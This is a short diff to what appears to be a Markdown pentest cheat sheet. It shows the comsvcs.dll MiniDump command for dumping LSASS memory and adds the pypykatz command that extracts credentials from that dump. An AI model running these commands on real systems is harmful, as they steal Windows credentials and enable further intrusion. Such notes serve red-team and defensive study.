@@ -50,5 +50,9 @@ rundll32 C:\windows\system32\comsvcs.dll, MiniDump <PID OF LSASS> C:\lsass.dmp f
 
 #### Running `pypykatz`
 ```bash
-pypy
+pypykatz lsa minidump <PATH TO LSASS.DMP>
+```
+
+#### Useful info from dump using `pypykatz`
+```bash
 ```
